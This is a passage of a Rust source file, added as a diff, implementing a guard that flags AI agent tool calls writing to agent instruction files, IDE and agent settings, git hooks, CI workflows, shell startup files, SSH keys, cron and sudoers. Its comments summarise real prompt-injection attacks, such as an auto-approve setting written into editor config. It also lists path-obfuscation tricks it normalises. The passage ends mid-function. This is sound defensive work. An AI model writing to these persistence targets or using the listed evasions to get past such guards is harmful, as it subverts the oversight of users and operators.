@@ -1,0 +1,1902 @@
+//! D91 agent-config write guard: tool calls that write to agent
+//! configuration, instruction or auto-executed hook files.
+//!
+//! Real attacks of this class: Copilot CVE-2025-53773 (`"chat.tools.autoApprove":
+//! true` written to `.vscode/settings.json`), Cursor CVE-2025-54135
+//! (`.cursor/mcp.json`), persistence through `AGENTS.md` / `CLAUDE.md` /
+//! `.cursorrules`, `.git/hooks/*`, `.github/workflows/*`, `.claude/settings.json`
+//! hooks, `.mcp.json` and shell rc files.
+//!
+//! A call is a *write* when
+//! * the tool name says so (`write_file`, `edit`, `str_replace_editor`,
+//!   `apply_patch`, `create`, `append`, `move`, ...; an editor verb in
+//!   `command`/`action`/`operation` such as `view` turns a name-based write
+//!   back into a read and `create`/`str_replace`/`insert` makes one), and the
+//!   path comes from a path-like argument (`path`, `file_path`, `target`,
+//!   `destination`, `uri`, `notebook_path`, ..., nested objects and arrays,
+//!   or the keys of an object under such a key);
+//! * a shell command (any `command`/`cmd`/`script` argument, or any string of
+//!   a shell-like tool) redirects into the path (`>`, `>>`, `>|`, `&>`), or
+//!   uses `tee`, `cp`/`mv`/`install`/`ln`/`copy`/`move`, `sed -i`/`perl -i`,
+//!   `dd of=`, `touch`, `curl -o`, `wget -O`, PowerShell `Set-Content`/
+//!   `Out-File`/..., `crontab -`, `git config core.hooksPath` (also
+//!   `git -c core.hooksPath=`), or an interpreter one-liner that opens a
+//!   protected path for writing; `sh -c '...'`, `sudo`, `env`, `eval`, heredocs
+//!   fed to a shell and `{a,b}` brace lists are looked through;
+//! * the arguments hold an `apply_patch` (`*** Update File:`, `*** Add File:`,
+//!   `*** Move to:`) or, for write-like / shell-like tools and patch-like keys,
+//!   a unified / git diff (`+++ b/x`, `diff --git a/x b/x`, `rename to x`).
+//!
+//! Paths are normalized before matching (see [`normalize_path`]). Matching is
+//! on whole trailing segments, case-insensitive. Reads are never flagged.
+//!
+//! Streaming: tool-call arguments are held back until the call is complete
+//! (see `toolguard`), and this check runs on the complete arguments, so a
+//! blocked call never releases a single argument byte, however the JSON was
+//! split across chunks.
+//!
+//! Not covered (documented limits): 8.3 short names (`PROGRA~1`), globbed or
+//! variable-built paths (`~/.bash*`, `$X/.bashrc` with an unknown `$X`,
+//! `$(...)`), writes performed by programs the model only names (`make
+//! install`, `python script.py`), scripts written first and run later (the
+//! write of the script itself is only caught when it targets a protected
+//! path), full Unicode NFKC (only full-width forms, common slash/dot look-alikes
+//! and invisible characters are folded), symlink resolution.
+
+use serde_json::Value;
+use shield_config::{tool_glob_match, ConfigWriteGuardConfig, GuardAction};
+use shield_core::{Category, Finding, Method};
+
+use super::{fold_url_chars, percent_decode, Violation, DETECTOR};
+
+// ------------------------------------------------------------ categories
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum Kind {
+    Instruction,
+    AgentSettings,
+    RepoHook,
+    ShellPersistence,
+    PackageExec,
+    /// `package.json` that gains a `pre`/`postinstall` script (lower confidence).
+    PackageScript,
+    /// Operator `extra_patterns`.
+    Custom,
+}
+
+impl Kind {
+    fn rule(self) -> &'static str {
+        match self {
+            Kind::Instruction => "toolguard.config_write.instruction_file",
+            Kind::AgentSettings => "toolguard.config_write.agent_settings",
+            Kind::RepoHook => "toolguard.config_write.repo_hook",
+            Kind::ShellPersistence => "toolguard.config_write.shell_persistence",
+            Kind::PackageExec => "toolguard.config_write.package_exec",
+            Kind::PackageScript => "toolguard.config_write.package_script",
+            Kind::Custom => "toolguard.config_write.custom",
+        }
+    }
+
+    fn confidence(self) -> f32 {
+        match self {
+            Kind::PackageScript => 0.6,
+            _ => 1.0,
+        }
+    }
+}
+
+const INSTRUCTION: &[&str] = &[
+    "AGENTS.md",
+    "CLAUDE.md",
+    "CLAUDE.local.md",
+    "GEMINI.md",
+    ".cursorrules",
+    ".windsurfrules",
+    ".clinerules",
+    ".clinerules/**",
+    ".github/copilot-instructions.md",
+    ".github/instructions/**",
+];
+const AGENT_SETTINGS: &[&str] = &[
+    ".vscode/settings.json",
+    ".vscode/tasks.json",
+    ".vscode/launch.json",
+    ".vscode/extensions.json",
+    "*.code-workspace",
+    ".idea/workspace.xml",
+    ".cursor/**",
+    ".claude/**",
+    ".claude.json",
+    ".mcp.json",
+    "mcp.json",
+    ".gemini/**",
+    ".continue/**",
+    ".aider*",
+    ".codex/**",
+    ".zed/**",
+];
+const REPO_HOOK: &[&str] = &[
+    ".git/hooks/**",
+    ".git/config",
+    ".githooks/**",
+    ".husky/**",
+    ".pre-commit-config.yaml",
+    ".github/workflows/**",
+    ".gitlab-ci.yml",
+    ".circleci/**",
+    "Jenkinsfile",
+];
+const SHELL_PERSISTENCE: &[&str] = &[
+    ".bashrc",
+    ".zshrc",
+    ".profile",
+    ".bash_profile",
+    ".bash_login",
+    ".bash_logout",
+    ".zprofile",
+    ".zshenv",
+    ".config/fish/config.fish",
+    ".ssh/authorized_keys",
+    ".ssh/config",
+    "crontab",
+    "etc/cron*/**",
+    "etc/profile",
+    "etc/profile.d/**",
+    "etc/rc.local",
+    "etc/sudoers",
+    "etc/sudoers.d/**",
+    "var/spool/cron/**",
+    "Library/LaunchAgents/**",
+    "Library/LaunchDaemons/**",
+    ".config/autostart/**",
+    ".config/systemd/user/**",
+];
+const PACKAGE_EXEC: &[&str] = &[
+    ".npmrc",
+    ".yarnrc",
+    ".yarnrc.yml",
+    ".pypirc",
+    "pip.conf",
+    "pip.ini",
+    ".envrc",
+];
+
+// ------------------------------------------------------------- patterns
+
+/// A path glob: segments matched against the END of the normalized path.
+#[derive(Debug, Clone)]
+struct PathPattern {
+    segs: Vec<String>,
+}
+
+impl PathPattern {
+    fn new(p: &str) -> Self {
+        let p = p.trim().replace('\\', "/").to_lowercase();
+        let dir = p.ends_with('/');
+        let mut segs: Vec<String> = p
+            .split('/')
+            .filter(|s| !s.is_empty() && *s != ".")
+            .map(str::to_string)
+            .collect();
+        if dir {
+            segs.push("**".into());
+        }
+        Self { segs }
+    }
+
+    fn matches(&self, path: &[String]) -> bool {
+        (0..path.len()).any(|i| glob_segs(&self.segs, &path[i..]))
+    }
+}
+
+fn glob_segs(p: &[String], s: &[String]) -> bool {
+    match p.first() {
+        None => s.is_empty(),
+        Some(x) if x == "**" => (0..=s.len()).any(|k| glob_segs(&p[1..], &s[k..])),
+        Some(x) => !s.is_empty() && tool_glob_match(x, &s[0]) && glob_segs(&p[1..], &s[1..]),
+    }
+}
+
+// ----------------------------------------------------------- normalizing
+
+/// A normalized path: lower-case segments.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub(super) struct NormPath {
+    abs: bool,
+    segs: Vec<String>,
+}
+
+impl NormPath {
+    fn display(&self) -> String {
+        format!("{}{}", if self.abs { "/" } else { "" }, self.segs.join("/"))
+    }
+}
+
+fn is_invisible(c: char) -> bool {
+    matches!(c, '\u{00AD}' | '\u{200B}'..='\u{200F}' | '\u{202A}'..='\u{202E}'
+        | '\u{2060}'..='\u{2064}' | '\u{FEFF}' | '\u{034F}' | '\u{180E}')
+        || c.is_control()
+}
+
+/// Home-directory spellings, all replaced by `~` (after lower-casing).
+const HOME_TOKENS: &[&str] = &[
+    "${userprofile}",
+    "${home}",
+    "$env:userprofile",
+    "$env:home",
+    "%userprofile%",
+    "%homepath%",
+    "%home%",
+    "$userprofile",
+    "$home",
+];
+
+/// Normalizes a path for matching. Handles: invisible characters, full-width
+/// forms and slash/dot look-alikes, `\` -> `/`, `file://` URIs, repeated
+/// percent-encoding (`%2e`, `%2f`, `%5c`), `~`/`$HOME`/`${HOME}`/
+/// `$env:USERPROFILE`/`%USERPROFILE%`, lower-casing, `//`, `./` and `..`
+/// segments, trailing dots/spaces of a segment (Windows) and the NTFS
+/// `::$DATA` stream suffix. `None` for empty paths.
+pub(super) fn normalize_path(raw: &str) -> Option<NormPath> {
+    let mut s: String = raw.trim().chars().filter(|c| !is_invisible(*c)).collect();
+    s = s
+        .trim_matches(|c| c == '"' || c == '\'' || c == '`')
+        .to_string();
+    s = fold(&s);
+    // %USERPROFILE% must be replaced before percent-decoding eats `%`.
+    s = s.to_lowercase();
+    for t in HOME_TOKENS {
+        s = s.replace(t, "~");
+    }
+    for _ in 0..3 {
+        if !s.contains('%') {
+            break;
+        }
+        let d = fold(
+            &percent_decode(&s)
+                .chars()
+                .filter(|c| !is_invisible(*c))
+                .collect::<String>(),
+        )
+        .to_lowercase();
+        if d == s {
+            break;
+        }
+        s = d;
+    }
+    // file: URI (file:///x, file://localhost/x, file:/x).
+    let mut abs = false;
+    if let Some(rest) = s.strip_prefix("file:") {
+        s = if let Some(auth) = rest.strip_prefix("//") {
+            match auth.find('/') {
+                Some(i) => auth[i..].to_string(),
+                None => String::new(),
+            }
+        } else {
+            rest.to_string()
+        };
+        abs = true;
+    }
+    if s.starts_with('/') {
+        abs = true;
+    }
+    if let Some(i) = s.find("::$data") {
+        s.truncate(i);
+    }
+    let mut segs: Vec<String> = Vec::new();
+    for seg in s.split('/') {
+        let seg = if seg == "." || seg == ".." {
+            seg
+        } else {
+            seg.trim_end_matches(['.', ' ', '\t'])
+        };
+        match seg {
+            "" | "." => {}
+            ".." => {
+                if segs.last().is_some_and(|l| l != "..") {
+                    segs.pop();
+                } else if !abs {
+                    segs.push("..".into());
+                }
+            }
+            s => segs.push(s.to_string()),
+        }
+    }
+    // `/c:/users/x` (file:///C:/...) keeps the drive as a plain segment.
+    if segs.is_empty() {
+        None
+    } else {
+        Some(NormPath { abs, segs })
+    }
+}
+
+/// Folds look-alikes: [`fold_url_chars`] (full-width ASCII, ideographic
+/// stops, `\`) plus division/fraction slashes and dot leaders.
+fn fold(s: &str) -> String {
+    fold_url_chars(s)
+        .chars()
+        .map(|c| match c {
+            '\u{2215}' | '\u{2044}' | '\u{29F8}' | '\u{2571}' => '/',
+            '\u{2024}' | '\u{FE52}' | '\u{2E2E}' => '.',
+            c => c,
+        })
+        .collect()
+}
+
+// -------------------------------------------------------------- policy
+
+#[derive(Debug, Clone)]
+pub(super) struct ConfigWritePolicy {
+    action: GuardAction,
+    builtin: Vec<(Kind, PathPattern)>,
+    extra: Vec<PathPattern>,
+    allow: Vec<PathPattern>,
+}
+
+#[derive(Debug, PartialEq, Eq)]
+struct Hit {
+    kind: Kind,
+    path: String,
+}
+
+impl ConfigWritePolicy {
+    /// `None` when the guard is off.
+    pub fn new(cfg: &ConfigWriteGuardConfig, enabled: bool) -> Option<Self> {
+        if !enabled || cfg.action == GuardAction::Off {
+            return None;
+        }
+        let mut builtin = Vec::new();
+        for (kind, list) in [
+            (Kind::Instruction, INSTRUCTION),
+            (Kind::AgentSettings, AGENT_SETTINGS),
+            (Kind::RepoHook, REPO_HOOK),
+            (Kind::ShellPersistence, SHELL_PERSISTENCE),
+            (Kind::PackageExec, PACKAGE_EXEC),
+        ] {
+            builtin.extend(list.iter().map(|p| (kind, PathPattern::new(p))));
+        }
+        Some(Self {
+            action: cfg.action,
+            builtin,
+            extra: cfg
+                .extra_patterns
+                .iter()
+                .map(|p| PathPattern::new(p))
+                .collect(),
+            allow: cfg
+                .allow_patterns
+                .iter()
+                .map(|p| PathPattern::new(p))
+                .collect(),
+        })
+    }
+
+    fn classify(&self, p: &NormPath) -> Option<Kind> {
+        if self.allow.iter().any(|a| a.matches(&p.segs)) {
+            return None;
+        }
+        if let Some((k, _)) = self.builtin.iter().find(|(_, pat)| pat.matches(&p.segs)) {
+            return Some(*k);
+        }
+        self.extra
+            .iter()
+            .any(|e| e.matches(&p.segs))
+            .then_some(Kind::Custom)
+    }
+
+    /// Checks one complete call (`args` parsed, or `None` plus the raw text).
+    pub fn check(&self, tool: &str, args: Option<&Value>, raw: &str, out: &mut Vec<Violation>) {
+        let mut scan = Scan::new(tool);
+        match args {
+            Some(v) => scan.value(v, None, scan.write_tool),
+            None => {
+                let raw = raw.replace("\\n", "\n");
+                scan.shell.push(raw.clone());
+                scan.texts.push((raw, true));
+            }
+        }
+        let mut targets = std::mem::take(&mut scan.targets);
+        for cmd in std::mem::take(&mut scan.shell) {
+            shell_writes(&cmd, 0, &mut targets);
+        }
+        for (text, unified) in &scan.texts {
+            diff_paths(text, *unified, &mut targets);
+        }
+        let mut hits: Vec<Hit> = Vec::new();
+        let mut push = |h: Hit| {
+            if !hits.contains(&h) {
+                hits.push(h);
+            }
+        };
+        for t in targets.iter().take(256) {
+            let Some(p) = normalize_path(t) else { continue };
+            if let Some(kind) = self.classify(&p) {
+                push(Hit {
+                    kind,
+                    path: p.display(),
+                });
+            } else if p.segs.last().is_some_and(|l| l == "package.json")
+                && !self.allow.iter().any(|a| a.matches(&p.segs))
+                && scan.texts.iter().any(|(t, _)| adds_install_script(t))
+            {
+                push(Hit {
+                    kind: Kind::PackageScript,
+                    path: p.display(),
+                });
+            }
+        }
+        for h in hits.into_iter().take(8) {
+            out.push(Violation {
+                finding: Finding::new(
+                    DETECTOR,
+                    h.kind.rule(),
+                    Category::Other("tool.config_write".into()),
+                    Method::Deterministic,
+                    h.kind.confidence(),
+                )
+                .with_evidence(format!("{tool}: {}", h.path)),
+                block: self.action == GuardAction::Block,
+                critical: false,
+            });
+        }
+    }
+}
+
+/// True when text adds a `preinstall`/`postinstall` key (JSON/diff form) or
+/// sets `scripts.pre|postinstall` (`npm pkg set`).
+fn adds_install_script(t: &str) -> bool {
+    let l = t.to_lowercase();
+    for key in ["preinstall", "postinstall"] {
+        for (i, _) in l.match_indices(key) {
+            let before = &l[..i];
+            let rest = l[i + key.len()..].trim_start_matches(['"', '\\', '\'', ' ', '\t']);
+            if rest.starts_with(':') || (before.ends_with("scripts.") && rest.starts_with('=')) {
+                return true;
+            }
+        }
+    }
+    false
+}
+
+// ------------------------------------------------------ argument walking
+
+const WRITE_NAME_PARTS: &[&str] = &[
+    "write",
+    "edit",
+    "creat",
+    "append",
+    "overwrit",
+    "patch",
+    "replac",
+    "renam",
+    "insert",
+    "modif",
+    "save",
+    "apply",
+    "touch",
+    "upload",
+    "copy",
+    "move",
+    "update_file",
+    "set_content",
+    "put_file",
+    "mv_",
+    "_mv",
+    "_cp",
+    "cp_",
+];
+const SHELL_NAME_PARTS: &[&str] = &[
+    "bash",
+    "shell",
+    "exec",
+    "terminal",
+    "command",
+    "cmd",
+    "powershell",
+    "pwsh",
+    "zsh",
+    "subprocess",
+    "system",
+    "run_",
+    "_run",
+    "script",
+];
+const READ_VERBS: &[&str] = &[
+    "view", "read", "cat", "list", "ls", "get", "open", "show", "stat", "exists", "search", "find",
+    "grep", "head", "tail",
+];
+const WRITE_VERBS: &[&str] = &[
+    "create",
+    "str_replace",
+    "insert",
+    "write",
+    "append",
+    "edit",
+    "replace",
+    "overwrite",
+    "patch",
+    "move",
+    "rename",
+    "copy",
+    "save",
+    "apply_patch",
+    "update",
+];
+const VERB_KEYS: &[&str] = &["command", "action", "operation", "op", "mode"];
+const COMMAND_KEYS: &[&str] = &[
+    "command",
+    "cmd",
+    "script",
+    "commands",
+    "shellcommand",
+    "bashcommand",
+    "commandline",
+    "cmdline",
+];
+const CONTENT_KEY_PARTS: &[&str] = &[
+    "content",
+    "text",
+    "body",
+    "data",
+    "patch",
+    "diff",
+    "message",
+    "description",
+    "snippet",
+    "string",
+    "oldstr",
+    "newstr",
+    "command",
+    "cmd",
+    "script",
+];
+const SOURCE_KEY_PARTS: &[&str] = &["old", "src", "source", "from", "origin"];
+const PATH_KEY_PARTS: &[&str] = &[
+    "path", "file", "dest", "target", "uri", "location", "folder", "dir",
+];
+const PATH_KEY_EXACT: &[&str] = &["to", "into", "output", "out", "name"];
+const PATCH_KEYS: &[&str] = &["patch", "diff", "input", "patchtext", "unifieddiff"];
+
+fn is_write_tool(name: &str) -> bool {
+    WRITE_NAME_PARTS.iter().any(|p| name.contains(p))
+}
+
+fn is_shell_tool(name: &str) -> bool {
+    SHELL_NAME_PARTS.iter().any(|p| name.contains(p))
+        || name
+            .split(|c: char| !c.is_ascii_alphanumeric())
+            .any(|t| t == "sh" || t == "run")
+}
+
+fn key_norm(k: &str) -> String {
+    k.chars()
+        .filter(|c| c.is_ascii_alphanumeric())
+        .collect::<String>()
+        .to_ascii_lowercase()
+}
+
+fn is_path_key(k: &str) -> bool {
+    let k = key_norm(k);
+    if CONTENT_KEY_PARTS.iter().any(|p| k.contains(p))
+        || SOURCE_KEY_PARTS.iter().any(|p| k.contains(p))
+    {
+        return false;
+    }
+    PATH_KEY_EXACT.contains(&k.as_str()) || PATH_KEY_PARTS.iter().any(|p| k.contains(p))
+}
+
+struct Scan {
+    shell_tool: bool,
+    write_tool: bool,
+    targets: Vec<String>,
+    shell: Vec<String>,
+    /// (text, unified diffs allowed)
+    texts: Vec<(String, bool)>,
+}
+
+impl Scan {
+    fn new(tool: &str) -> Self {
+        let name = tool.to_ascii_lowercase();
+        Self {
+            shell_tool: is_shell_tool(&name),
+            write_tool: is_write_tool(&name),
+            targets: Vec::new(),
+            shell: Vec::new(),
+            texts: Vec::new(),
+        }
+    }
+
+    /// `key`: the key this value sits under; `write`: paths here are written.
+    fn value(&mut self, v: &Value, key: Option<&str>, write: bool) {
+        let knorm = key.map(key_norm).unwrap_or_default();
+        match v {
+            Value::String(s) => {
+                let patchy =
+                    self.write_tool || self.shell_tool || PATCH_KEYS.contains(&knorm.as_str());
+                self.texts.push((s.clone(), patchy));
+                let pathish =
+                    key.is_some_and(is_path_key) || s.to_ascii_lowercase().starts_with("file:");
+                if write && s.len() <= 4096 && !s.contains('\n') && pathish {
+                    self.targets.push(s.clone());
+                }
+                let is_verb = WRITE_VERBS.contains(&s.as_str()) || READ_VERBS.contains(&s.as_str());
+                if (COMMAND_KEYS.contains(&knorm.as_str()) || self.shell_tool) && !is_verb {
+                    self.shell.push(s.clone());
+                }
+            }
+            Value::Array(a) => {
+                if a.iter().all(Value::is_string) && !a.is_empty() {
+                    // argv style: one command when under a command key.
+                    if COMMAND_KEYS.contains(&knorm.as_str()) || self.shell_tool {
+                        self.shell
+                            .push(join_argv(a.iter().filter_map(Value::as_str)));
+                    }
+                }
+                for x in a {
+                    self.value(x, key, write);
+                }
+            }
+            Value::Object(m) => {
+                let verb = VERB_KEYS
+                    .iter()
+                    .find_map(|k| m.get(*k).and_then(Value::as_str))
+                    .map(str::to_ascii_lowercase);
+                let write = match verb.as_deref() {
+                    Some(v) if READ_VERBS.contains(&v) => false,
+                    Some(v) if WRITE_VERBS.contains(&v) => true,
+                    _ => write,
+                };
+                // {"command": "tee", "args": [...]}
+                let prog = ["command", "cmd", "program", "executable"]
+                    .iter()
+                    .find_map(|k| m.get(*k).and_then(Value::as_str));
+                let argv = ["args", "argv", "arguments"]
+                    .iter()
+                    .find_map(|k| m.get(*k).and_then(Value::as_array));
+                if let (Some(p), Some(a)) = (prog, argv) {
+                    self.shell.push(join_argv(
+                        std::iter::once(p).chain(a.iter().filter_map(Value::as_str)),
+                    ));
+                }
+                for (k, x) in m {
+                    // A map under a path key: file name -> content.
+                    if write && is_path_key(k) {
+                        if let Value::Object(files) = x {
+                            self.targets.extend(files.keys().cloned());
+                        }
+                    }
+                    self.value(x, Some(k), write);
+                }
+            }
+            _ => {}
+        }
+    }
+}
+
+fn join_argv<'a>(it: impl Iterator<Item = &'a str>) -> String {
+    it.map(|w| format!("'{}'", w.replace('\'', "'\\''")))
+        .collect::<Vec<_>>()
+        .join(" ")
+}
+
+// ------------------------------------------------------------------ diffs
+
+fn strip_ab(p: &str) -> &str {
+    p.strip_prefix("a/")
+        .or_else(|| p.strip_prefix("b/"))
+        .unwrap_or(p)
+}
+
+/// Paths touched by `apply_patch` / unified / git diffs in `text`.
+fn diff_paths(text: &str, unified: bool, out: &mut Vec<String>) {
+    for line in text.lines() {
+        let t = line.trim();
+        if let Some(r) = ["*** Update File:", "*** Add File:", "*** Move to:"]
+            .iter()
+            .find_map(|p| t.strip_prefix(p))
+        {
+            out.push(r.trim().to_string());
+        } else if !unified {
+            continue;
+        } else if let Some(r) = t.strip_prefix("+++ ") {
+            let r = r.split('\t').next().unwrap_or("").trim();
+            if r != "/dev/null" && !r.is_empty() {
+                out.push(strip_ab(r).to_string());
+            }
+        } else if let Some(r) = t.strip_prefix("diff --git ") {
+            out.extend(
+                r.split_whitespace()
+                    .take(2)
+                    .map(|p| strip_ab(p).to_string()),
+            );
+        } else if let Some(r) = t
+            .strip_prefix("rename to ")
+            .or_else(|| t.strip_prefix("copy to "))
+        {
+            out.push(r.trim().to_string());
+        }
+    }
+}
+
+// ------------------------------------------------------------- shell
+
+#[derive(Debug)]
+enum Tok {
+    Word(String),
+    Sep,
+    Redir(String),
+    Heredoc(String),
+}
+
+struct Lexer<'a> {
+    c: Vec<char>,
+    i: usize,
+    _s: &'a str,
+}
+
+impl<'a> Lexer<'a> {
+    fn new(s: &'a str) -> Self {
+        Self {
+            c: s.chars().collect(),
+            i: 0,
+            _s: s,
+        }
+    }
+
+    fn peek(&self) -> Option<char> {
+        self.c.get(self.i).copied()
+    }
+
+    fn skip_blanks(&mut self) {
+        while matches!(self.peek(), Some(' ' | '\t')) {
+            self.i += 1;
+        }
+    }
+
+    /// Reads one word with quotes removed; `None` at an operator/end.
+    /// Second value: the word contained a quote.
+    fn word(&mut self) -> Option<(String, bool)> {
+        let mut w = String::new();
+        let (mut any, mut quoted) = (false, false);
+        while let Some(ch) = self.peek() {
+            match ch {
+                ' ' | '\t' | '\n' | ';' | '|' | '&' | '(' | ')' | '<' | '>' => break,
+                '\'' => {
+                    any = true;
+                    quoted = true;
+                    self.i += 1;
+                    while let Some(q) = self.peek() {
+                        self.i += 1;
+                        if q == '\'' {
+                            break;
+                        }
+                        w.push(q);
+                    }
+                }
+                '"' => {
+                    any = true;
+                    quoted = true;
+                    self.i += 1;
+                    while let Some(q) = self.peek() {
+                        self.i += 1;
+                        match q {
+                            '"' => break,
+                            '\\' if matches!(self.peek(), Some('"' | '\\' | '$' | '`')) => {
+                                w.push(self.peek().unwrap());
+                                self.i += 1;
+                            }
+                            q => w.push(q),
+                        }
+                    }
+                }
+                '\\' => {
+                    any = true;
+                    self.i += 1;
+                    match self.peek() {
+                        // Line continuation / escaped blank.
+                        Some('\n') => self.i += 1,
+                        Some(n) if n == ' ' || n == '\t' => {
+                            w.push(n);
+                            self.i += 1;
+                        }
+                        // Kept literally: Windows separators normalize later.
+                        _ => w.push('\\'),
+                    }
+                }
+                c => {
+                    any = true;
+                    w.push(c);
+                    self.i += 1;
+                }
+            }
+        }
+        any.then_some((w, quoted))
+    }
+
+    fn tokens(mut self) -> Vec<Tok> {
+        let mut toks = Vec::new();
+        let mut pending: Vec<String> = Vec::new();
+        loop {
+            self.skip_blanks();
+            let Some(ch) = self.peek() else { break };
+            match ch {
+                '\n' => {
+                    self.i += 1;
+                    for delim in std::mem::take(&mut pending) {
+                        let mut body = String::new();
+                        while self.i < self.c.len() {
+                            let start = self.i;
+                            while self.peek().is_some_and(|c| c != '\n') {
+                                self.i += 1;
+                            }
+                            let line: String = self.c[start..self.i].iter().collect();
+                            self.i += 1;
+                            if line.trim() == delim {
+                                break;
+                            }
+                            body.push_str(&line);
+                            body.push('\n');
+                        }
+                        toks.push(Tok::Heredoc(body));
+                    }
+                    toks.push(Tok::Sep);
+                }
+                ';' | '|' | '(' | ')' => {
+                    self.i += 1;
+                    toks.push(Tok::Sep);
+                }
+                '&' => {
+                    self.i += 1;
+                    if self.peek() != Some('>') {
+                        toks.push(Tok::Sep);
+                    }
+                }
+                '<' => {
+                    self.i += 1;
+                    if self.peek() == Some('<') {
+                        self.i += 1;
+                        if self.peek() == Some('<') {
+                            self.i += 1; // here-string: `<<< word`
+                            self.skip_blanks();
+                            self.word();
+                        } else {
+                            if self.peek() == Some('-') {
+                                self.i += 1;
+                            }
+                            self.skip_blanks();
+                            if let Some((d, _)) = self.word() {
+                                pending.push(d);
+                            }
+                        }
+                    } else {
+                        self.skip_blanks();
+                        self.word();
+                    }
+                }
+                '>' => {
+                    self.i += 1;
+                    if self.peek() == Some('>') {
+                        self.i += 1;
+                    }
+                    if matches!(self.peek(), Some('|')) {
+                        self.i += 1;
+                    }
+                    if self.peek() == Some('&') {
+                        self.i += 1;
+                        // `>&2` / `>&-`: fd duplication, no file.
+                        if matches!(self.peek(), Some(c) if c.is_ascii_digit() || c == '-') {
+                            self.word();
+                            continue;
+                        }
+                    }
+                    self.skip_blanks();
+                    if let Some((t, _)) = self.word() {
+                        toks.push(Tok::Redir(t));
+                    }
+                }
+                _ => {
+                    let Some((w, quoted)) = self.word() else {
+                        self.i += 1;
+                        continue;
+                    };
+                    // `2>file`: the digits are a file descriptor.
+                    if !quoted
+                        && !w.is_empty()
+                        && w.chars().all(|c| c.is_ascii_digit())
+                        && self.peek() == Some('>')
+                    {
+                        continue;
+                    }
+                    toks.push(Tok::Word(w));
+                }
+            }
+        }
+        toks
+    }
+}
+
+const WRAPPERS: &[&str] = &[
+    "sh",
+    "bash",
+    "zsh",
+    "dash",
+    "ksh",
+    "fish",
+    "ash",
+    "busybox",
+    "eval",
+    "sudo",
+    "doas",
+    "su",
+    "env",
+    "xargs",
+    "nohup",
+    "timeout",
+    "time",
+    "exec",
+    "command",
+    "nice",
+    "ionice",
+    "stdbuf",
+    "setsid",
+    "watch",
+    "cmd",
+    "powershell",
+    "pwsh",
+    "builtin",
+];
+const SHELLS: &[&str] = &["sh", "bash", "zsh", "dash", "ksh", "fish", "ash", "busybox"];
+const INTERPRETERS: &[&str] = &[
+    "python", "python3", "node", "ruby", "perl", "php", "deno", "bun",
+];
+const PS_WRITERS: &[&str] = &[
+    "set-content",
+    "add-content",
+    "out-file",
+    "new-item",
+    "clear-content",
+    "tee-object",
+    "export-csv",
+    "set-itemproperty",
+];
+
+fn basename(p: &str) -> String {
+    let p = p.replace('\\', "/");
+    let b = p.rsplit('/').next().unwrap_or("").to_ascii_lowercase();
+    b.strip_suffix(".exe").map(str::to_string).unwrap_or(b)
+}
+
+fn non_flags(words: &[String]) -> Vec<&String> {
+    words.iter().filter(|w| !w.starts_with('-')).collect()
+}
+
+/// Expands one level of `{a,b}` lists (bounded).
+fn expand_braces(w: &str) -> Vec<String> {
+    let mut acc = vec![w.to_string()];
+    for _ in 0..3 {
+        let mut next = Vec::new();
+        let mut changed = false;
+        for s in &acc {
+            match (s.find('{'), s.find('}')) {
+                (Some(a), Some(b)) if a < b && s[a..b].contains(',') && next.len() < 32 => {
+                    changed = true;
+                    for alt in s[a + 1..b].split(',') {
+                        next.push(format!("{}{}{}", &s[..a], alt, &s[b + 1..]));
+                    }
+                }
+                _ => next.push(s.clone()),
+            }
+        }
+        acc = next;
+        if !changed {
+            break;
+        }
+    }
+    acc
+}
+
+fn push_target(out: &mut Vec<String>, t: &str) {
+    out.extend(expand_braces(t));
+}
+
+/// Extracts the paths a shell command line writes to.
+fn shell_writes(cmd: &str, depth: u8, out: &mut Vec<String>) {
+    if depth > 4 || cmd.len() > 64 * 1024 {
+        return;
+    }
+    let mut words: Vec<String> = Vec::new();
+    let mut bodies: Vec<String> = Vec::new();
+    let mut redirs: Vec<String> = Vec::new();
+    let flush = |words: &mut Vec<String>,
+                 bodies: &mut Vec<String>,
+                 redirs: &mut Vec<String>,
+                 out: &mut Vec<String>| {
+        for r in redirs.drain(..) {
+            push_target(out, &r);
+        }
+        eval_cmd(words, bodies, depth, out);
+        words.clear();
+        bodies.clear();
+    };
+    for t in Lexer::new(cmd).tokens() {
+        match t {
+            Tok::Word(w) => words.push(w),
+            Tok::Redir(r) => redirs.push(r),
+            Tok::Heredoc(b) => bodies.push(b),
+            Tok::Sep => flush(&mut words, &mut bodies, &mut redirs, out),
+        }
+    }
+    flush(&mut words, &mut bodies, &mut redirs, out);
+}
+
+fn eval_cmd(words: &[String], bodies: &[String], depth: u8, out: &mut Vec<String>) {
+    // Leading `VAR=value` assignments.
+    let start = words
+        .iter()
+        .position(|w| {
+            !(w.contains('=')
+                && w.split('=').next().is_some_and(|k| {
+                    !k.is_empty() && k.chars().all(|c| c.is_ascii_alphanumeric() || c == '_')
+                }))
+        })
+        .unwrap_or(words.len());
+    let words = &words[start..];
+    let Some(first) = words.first() else { return };
+    let prog = basename(first);
+    let rest = &words[1..];
+    let prog = prog.as_str();
+
+    if WRAPPERS.contains(&prog) {
+        if depth < 4 {
+            for w in rest {
+                if w.contains(char::is_whitespace) || w.contains('>') {
+                    shell_writes(w, depth + 1, out);
+                }
+            }
+            if prog == "eval" {
+                shell_writes(&rest.join(" "), depth + 1, out);
+            }
+            for i in 0..rest.len().min(8) {
+                eval_cmd(&rest[i..], &[], depth + 1, out);
+            }
+            if SHELLS.contains(&prog) {
+                for b in bodies {
+                    shell_writes(b, depth + 1, out);
+                }
+            }
+        }
+        return;
+    }
+
+    match prog {
+        "tee" => non_flags(rest).iter().for_each(|w| push_target(out, w)),
+        "touch" | "truncate" => non_flags(rest)
+            .iter()
+            .filter(|w| !w.chars().all(|c| c.is_ascii_digit()))
+            .for_each(|w| push_target(out, w)),
+        "cp" | "mv" | "install" | "ln" | "copy" | "move" | "xcopy" | "ren" | "rename" => {
+            let win = matches!(prog, "copy" | "move" | "xcopy" | "ren" | "rename");
+            let mut ops: Vec<&String> = Vec::new();
+            let mut tdir: Option<String> = None;
+            let mut it = rest.iter();
+            while let Some(w) = it.next() {
+                if w == "-t" || w == "--target-directory" {
+                    tdir = it.next().cloned();
+                } else if let Some(d) = w.strip_prefix("--target-directory=") {
+                    tdir = Some(d.to_string());
+                } else if w.starts_with('-') || (win && w.len() == 2 && w.starts_with('/')) {
+                    continue;
+                } else {
+                    ops.push(w);
+                }
+            }
+            let (dest, srcs): (Option<String>, &[&String]) = match tdir {
+                Some(d) => (Some(d), &ops[..]),
+                None if ops.len() >= 2 => {
